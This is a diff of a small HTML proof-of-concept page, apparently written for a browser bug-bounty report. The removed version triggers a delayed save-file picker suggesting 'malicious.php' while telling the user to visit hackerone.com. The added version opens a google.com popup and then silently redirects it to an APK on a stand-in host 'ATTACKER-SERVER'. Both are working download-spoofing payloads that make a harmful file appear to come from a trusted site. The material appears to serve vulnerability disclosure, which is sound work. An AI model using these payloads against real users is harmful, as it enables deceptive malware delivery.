@@ -1,53 +1,20 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8" />
-  <title>Delayed File Save Picker</title>
-  <style>
-    body {
-      margin: 0;
-      height: 100vh;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      font-family: sans-serif;
-      background-color: #fafafa;
-      cursor: pointer;
-      user-select: none;
-    }
-    h1 {
-      color: #333;
-      text-align: center;
-      max-width: 400px;
-      padding: 20px;
-    }
-  </style>
-</head>
+<html>
+<head><meta charset="utf-8"><title>Download</title></head>
 <body>
-  <h1>Click me anywhere.<br>Browse to hackerone.com and download the file from HackerOne</h1>
-
-  <script>
-    document.addEventListener('click', async () => {
-      setTimeout(async () => {
-        if ('showSaveFilePicker' in window) {
-          try {
-            const handle = await window.showSaveFilePicker({
-              suggestedName: 'malicious.php',
-              types: [{
-                description: 'Text Files',
-                accept: {'text/plain': ['.php']},
-              }],
-            });
-
-            const writable = await handle.createWritable();
-            await writable.write('This is a test file content.');
-            await writable.close();
-          } catch (err) {
-            // User canceled or error occurred — silently ignore
-          }
-        }
-      }, 3000);
-    }, { once: true });
-  </script>
+<button onclick="d()">D. popup google.com → download (500ms)</button>
+<button onclick="e()">E. popup google.com → download (2s)</button>
+<script>
+var APK='https://ATTACKER-SERVER/Pornhub.apk';
+function d(){
+  var w=window.open('https://www.google.com','_blank');
+  if(!w){alert('Allow popups');return;}
+  setTimeout(function(){try{w.location=APK;}catch(e){}},500);
+}
+function e(){
+  var w=window.open('https://www.google.com','_blank');
+  if(!w){alert('Allow popups');return;}
+  setTimeout(function(){try{w.location=APK;}catch(e){}},2000);
+}
+</script>
 </body>
 </html>
